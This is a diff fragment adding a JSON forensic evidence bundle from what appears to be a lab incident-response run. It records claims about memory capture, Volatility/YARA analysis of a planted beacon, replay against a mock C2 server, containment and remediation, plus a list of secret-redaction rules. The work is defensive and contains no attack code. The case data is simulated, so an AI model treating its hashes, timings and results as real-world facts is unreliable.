+    "missing": [
+      "anchor (checkpoint.tsr / checkpoint.anchor.json)",
+      "raw memory dump (hash/size only; not included)"
+    ],
+    "tamper_self_checks": {
+      "tamper_detected": true,
+      "tamper_code": "payload_hash_mismatch",
+      "tamper_line": 2,
+      "tamper_seq": 1,
+      "tampered_artifact": "tamper/ledger-tampered.jsonl",
+      "truncation_detected": true,
+      "truncation_code": "tail_truncation",
+      "truncation_seq": 7,
+      "truncated_artifact": "tamper/ledger-truncated.jsonl"
+    }
+  },
+  "claims": [
+    {
+      "claim_id": "C-capture",
+      "text": "Live point pnt_e2db69a6cb7fbf71d1cb captured from original mch_f2803f3e902f7cb7a5de with capture pause 5 ms, point ready 2319 ms and point pin wait 15156 ms; provenance marker readback=True; held.json guard checked=True.",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:1",
+        "ev:receipt:stage-capture.json"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-capture.json",
+          "sha256": "35c284db1b7dafe5997364a24e93e813e43c4054e672e513e84ed821976543f0",
+          "bytes": 2154
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=1",
+          "sha256": "febafc23c4a6840434e6842f434bc59e7e8997b49bdc1fc39aa5aa61ae1929cb",
+          "bytes": 1998
+        }
+      ],
+      "stage_ids": [
+        "capture"
+      ]
+    },
+    {
+      "claim_id": "C-fork-isolation",
+      "text": "Acquisition fork mch_fa0043969cce0d947ccd started in 207 ms on fresh network twin-acq-iso-1798592155 with eth0=none; isolation probes: DNS FAIL, TCP 1.1.1.1:80 FAIL, peer mock C2 FAIL, local service OK HTTP/1.1 200 OK.",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:2",
+        "ev:receipt:stage-fork.json"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-fork.json",
+          "sha256": "514568851431b874ed2c60ee8522da805f9b3606e114958691ac34a08edfc1f3",
+          "bytes": 1233
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=2",
+          "sha256": "46a18ad8173c45ae8b2638c03fac9c8843a3634c825ac1d44d29aba12d4b97cd",
+          "bytes": 1420
+        }
+      ],
+      "stage_ids": [
+        "fork-acquisition",
+        "isolation-probe"
+      ]
+    },
+    {
+      "claim_id": "C-acquisition",
+      "text": "avml 0.21.0 (sha256 e75597dcdcaaa847…) acquired 2143338528 bytes inside fork mch_fa0043969cce0d947ccd in 48441 ms; copy-out 10729 ms; in-fork == out-of-fork sha256 4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7 (hash_match=True); provenance marker occurrences 5 (other markers 0); provenance_marker_ok=True.",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:3",
+        "ev:receipt:stage-acquire.json",
+        "ev:dump-metadata"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-acquire.json",
+          "sha256": "ca2682174ef359c0b432008d219a49a6a2e7d3367d038c5e03f8dd5a34993a4b",
+          "bytes": 1666
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=3",
+          "sha256": "22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d",
+          "bytes": 1873
+        },
+        {
+          "path": "(memory dump not included in bundle)",
+          "sha256": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+          "bytes": 2143338528
+        }
+      ],
+      "stage_ids": [
+        "acquisition"
+      ]
+    },
+    {
+      "claim_id": "C-analysis",
+      "text": "Volatility 3 2.28.2 + YARA (twin_beacon.yar, sha256 76aa63d9cffaaf09…) analysed dump 4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7 in 71711 ms (peak RSS 2107988 KiB): banner_match=True, pslist_match=True (105 rows), bash_match=True (8 rows), sockstat_match=None (231 rows), malfind_match=True (0 rows), YARA rule hits=1 / string hits=4819; ground_truth_match=True. Analyst location: twin-b (boxd-host (twin-b); analysis ran on the host, not an isolated analyst OCI machine).",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:4",
+        "ev:receipt:stage-analyze.json"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-analyze.json",
+          "sha256": "e99dd3b982b51c021ed58b73ff585c5dbb1a6a77bc7ec1b08a1a20213a94f147",
+          "bytes": 5683
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=4",
+          "sha256": "877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a",
+          "bytes": 4916
+        }
+      ],
+      "stage_ids": [
+        "analysis"
+      ]
+    },
+    {
+      "claim_id": "C-replay",
+      "text": "Branching replay differential 1/1 runs: R1 (fresh network, egress none) 0/3 answered; R2 (mock-C2 network, egress all) 8/5 ACK lines; R1b (mock-C2 network, egress none) 7/5 ACK lines; conntrack method flush; attempt_log_sha256 04b3e19465b45e0b33e2b39ebdb7f3d66f17e8579f9d21672fb824d8b0e885b6.",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:5",
+        "ev:receipt:stage-replay.json"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-replay.json",
+          "sha256": "0981ab132ce011d3010bba801061ed6c15b27b85bb5a0d695262618be8a624ea",
+          "bytes": 6519
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=5",
+          "sha256": "87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1",
+          "bytes": 5523
+        }
+      ],
+      "stage_ids": [
+        "replay"
+      ]
+    },
+    {
+      "claim_id": "C-containment",
+      "text": "Containment flipped original mch_f2803f3e902f7cb7a5de eth0 egress all → none via API in 12 ms; outbound curl `blocked_timeout`, external DNS `nxdomain`, original HTTP 200 while still running; same-network peer reachable=True (outbound-internet only, not lateral isolation); egress restored=True.",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:6",
+        "ev:receipt:stage-contain.json"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-contain.json",
+          "sha256": "994de789f4e40e7f6ba526ed9af9c7b2c20350bce36c15d5f6c9775f3ac7c128",
+          "bytes": 3155
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=6",
+          "sha256": "6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8",
+          "bytes": 3014
+        }
+      ],
+      "stage_ids": [
+        "containment"
+      ]
+    },
+    {
+      "claim_id": "C-remediation",
+      "text": "Remediation proven in twins: patched proof twin probe `beacon_absent_app_200` (pid=none bin=no cron=no app=200) vs unpatched rollback twin `beacon_present_app_200` (pid=13461 bin=yes cron=yes app=200); probe_differential_ok=True; original_untouched=True (pid unchanged=True, hashes unchanged=True, HTTP 200→200); rollback_ok=True; patch sha256 996fb589f2bdf63aa75b66c022db16ff2f69114a38a01dafbf3924347b63c8f4. Warm-reboot YARA diagnostic recorded as measured (not a pass gate): after_reboot rule hits=1, pslist beacon rows=0.",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:ledger:seq:7",
+        "ev:receipt:stage-remediate.json"
+      ],
+      "artifacts": [
+        {
+          "path": "stage-remediate.json",
+          "sha256": "939785d4436b3e3fc88430f2ad943a5c0fbba19159017a5e13d4ea4bbb8aec50",
+          "bytes": 5567
+        },
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "ledger.jsonl#seq=7",
+          "sha256": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+          "bytes": 5266
+        }
+      ],
+      "stage_ids": [
+        "remediation"
+      ]
+    },
+    {
+      "claim_id": "C-verification",
+      "text": "Independent offline verification of the 8-entry ledger (checkpoint tree_size 8, head 9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58, Merkle root e6ab5adeb4f2722e49dc5fc97c4fd6d441d43869c1b09fe03b42250d89556953, out-of-band pinned key ec23fcac01d559a196fe06d44bc2c4e465f98a3469fd0811db7af70e81202cbb fp ec397a6b30e4c65f) yields state UNANCHORED (anchor_absent): ledger chain, checkpoint signature and Merkle root verify, but no RFC 3161 external anchor is present (checkpoint is signed but not externally timestamped). Anchor: ABSENT — no checkpoint.tsr / checkpoint.anchor.json (unanchored).",
+      "status": "inconclusive",
+      "evidence_ids": [
+        "ev:ledger:seq:0",
+        "ev:ledger:seq:7",
+        "ev:checkpoint",
+        "ev:pubkey"
+      ],
+      "artifacts": [
+        {
+          "path": "ledger.jsonl",
+          "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+          "bytes": 26040
+        },
+        {
+          "path": "checkpoint.json",
+          "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+          "bytes": 472
+        },
+        {
+          "path": "case.pub",
+          "sha256": "9254e70985a97d9936e5b8d857c2506cd9947a3eeb4f9fe42837e59d1ae0909e",
+          "bytes": 65
+        },
+        {
+          "path": "ledger.jsonl#seq=0",
+          "sha256": "8fb171b00cdd5f334678f1b0cff5b65dfde2b44e4708a1badee1bf2e60dccdd4",
+          "bytes": 2022
+        },
+        {
+          "path": "ledger.jsonl#seq=7",
+          "sha256": "9b1c05f739ad88939718035669de4d3fb53c404c33406790cb3577b239707d58",
+          "bytes": 5266
+        }
+      ],
+      "stage_ids": [
+        "self-checks",
+        "anchor"
+      ]
+    },
+    {
+      "claim_id": "C-negative-controls",
+      "text": "Recorded negative controls: tamper_detected=True (code payload_hash_mismatch, line 2, seq 1); truncation_detected=True (code tail_truncation, seq 7).",
+      "status": "pass",
+      "evidence_ids": [
+        "ev:file:tamper/ledger-tampered.jsonl",
+        "ev:file:tamper/ledger-truncated.jsonl"
+      ],
+      "artifacts": [
+        {
+          "path": "tamper/ledger-tampered.jsonl",
+          "sha256": "3e3ef4300f658ab382b84a4612de90f0d0afdc81cbc3eb022479a0796e0e118f",
+          "bytes": 26041
+        },
+        {
+          "path": "tamper/ledger-truncated.jsonl",
+          "sha256": "fe81c4c2174cf27c6b2aef01de4ee6eefdefac5ad2de2b64f8449ae0052cc7c9",
+          "bytes": 20773
+        },
+        {
+          "path": "verify.json",
+          "sha256": "4d2161740ed903f679e97a2b2e87f971396388bac7c969dac36494249c210606",
+          "bytes": 453
+        }
+      ],
+      "stage_ids": [
+        "self-checks"
+      ]
+    }
+  ],
+  "missing_evidence": [
+    "RFC 3161 external anchor: checkpoint.tsr / checkpoint.anchor.json not present (verification state UNANCHORED, not VALID)",
+    "Raw memory dump: not included in bundle (hash and size recorded in ev:dump-metadata and analysis payload)",
+    "Stage coverage NOT RUN: coverage.json manifest (coverage_ok / coverage_sha256 not in ledger)",
+    "Stage cold-boot-proof NOT RUN: cold-boot proof (yara_proof.cold_boot) not recorded",
+    "Stage controls NOT RUN: controls.log",
+    "Stage anchor NOT RUN: checkpoint.tsr (RFC 3161 token)",
+    "Stage anchor NOT RUN: checkpoint.anchor.json (anchor manifest)",
+    "Stage anchor NOT RUN: pinned TSA root",
+    "Record: raw mock-C2 / attempt log lines (bundle carries attempt_log_sha256 = 04b3e19465b45e0b33e2b39ebdb7f3d66f17e8579f9d21672fb824d8b0e885b6 only)",
+    "Record: Volatility/YARA output files (analysis outputs recorded as sha256 hashes only in analysis payload)",
+    "Record: raw memory dump (excluded by design; hash/size recorded)",
+    "Record: case private key (excluded by design; never included)"
+  ],
+  "redaction": {
+    "applied": true,
+    "rules": [
+      "private-key",
+      "pgp-private-key",
+      "aws-access-key-id",
+      "github-token",
+      "slack-token",
+      "openai-style-key",
+      "stripe-key",
+      "jwt",
+      "webhook-url",
+      "authorization-basic",
+      "bearer-token",
+      "uri-userinfo",
+      "cookie-header",
+      "secret-assignment",
+      "token-assignment"
+    ],
+    "redactions": 0,
+    "skipped_files": [],
+    "sealed_fields_preserved": [
+      "verification.ledger.content",
+      "verification.checkpoint.content",
+      "verification.pubkey.pinned",
+      "verification.anchor.tsr_base64",
+      "verification.anchor.pinned_roots"
+    ],
+    "warnings": [],
+    "counts": {}
+  },
+  "source": {
+    "kind": "case_dir",
+    "path": "results/boxd/incident/inc-2",
+    "files": [
+      {
+        "path": "case.pub",
+        "sha256": "9254e70985a97d9936e5b8d857c2506cd9947a3eeb4f9fe42837e59d1ae0909e",
+        "bytes": 65
+      },
+      {
+        "path": "checkpoint.json",
+        "sha256": "6545415ccf735059d5334f167f989d59b1835a126907277adf55925f5096c1e3",
+        "bytes": 472
+      },
+      {
+        "path": "ledger.jsonl",
+        "sha256": "9e1888b569782a1ad88a534ea5d6086711c21bf972e0a7a9af17d1ba84790bf9",
+        "bytes": 26040
+      },
+      {
+        "path": "stage-acquire.json",
+        "sha256": "ca2682174ef359c0b432008d219a49a6a2e7d3367d038c5e03f8dd5a34993a4b",
+        "bytes": 1666
+      },
+      {
+        "path": "stage-analyze.json",
+        "sha256": "e99dd3b982b51c021ed58b73ff585c5dbb1a6a77bc7ec1b08a1a20213a94f147",
+        "bytes": 5683
+      },
+      {
+        "path": "stage-capture.json",
+        "sha256": "35c284db1b7dafe5997364a24e93e813e43c4054e672e513e84ed821976543f0",
+        "bytes": 2154
+      },
+      {
+        "path": "stage-contain.json",
+        "sha256": "994de789f4e40e7f6ba526ed9af9c7b2c20350bce36c15d5f6c9775f3ac7c128",
+        "bytes": 3155
+      },
+      {
+        "path": "stage-fork.json",
+        "sha256": "514568851431b874ed2c60ee8522da805f9b3606e114958691ac34a08edfc1f3",
+        "bytes": 1233
+      },
+      {
+        "path": "stage-remediate.json",
+        "sha256": "939785d4436b3e3fc88430f2ad943a5c0fbba19159017a5e13d4ea4bbb8aec50",
+        "bytes": 5567
+      },
+      {
+        "path": "stage-replay.json",
+        "sha256": "0981ab132ce011d3010bba801061ed6c15b27b85bb5a0d695262618be8a624ea",
+        "bytes": 6519
+      },
+      {
+        "path": "summary.json",
+        "sha256": "30b62992aa3948cfc2c8b37f74e4bb719747e6e6dba930dce2bd5c3672885f05",
+        "bytes": 33132
+      },
+      {
+        "path": "summary.md",
+        "sha256": "bf3cb0ebac092ea35655bbf758dbef595446aabd68b96d5832b9f811f4ede5d8",
+        "bytes": 3981
+      },
+      {
+        "path": "tamper/ledger-tampered.jsonl",
+        "sha256": "3e3ef4300f658ab382b84a4612de90f0d0afdc81cbc3eb022479a0796e0e118f",
+        "bytes": 26041
+      },
+      {
+        "path": "tamper/ledger-truncated.jsonl",
+        "sha256": "fe81c4c2174cf27c6b2aef01de4ee6eefdefac5ad2de2b64f8449ae0052cc7c9",
+        "bytes": 20773
+      },
+      {
+        "path": "verify.json",
+        "sha256": "4d2161740ed903f679e97a2b2e87f971396388bac7c969dac36494249c210606",
+        "bytes": 453
+      }
+    ],
+    "skipped": []
+  }
+}
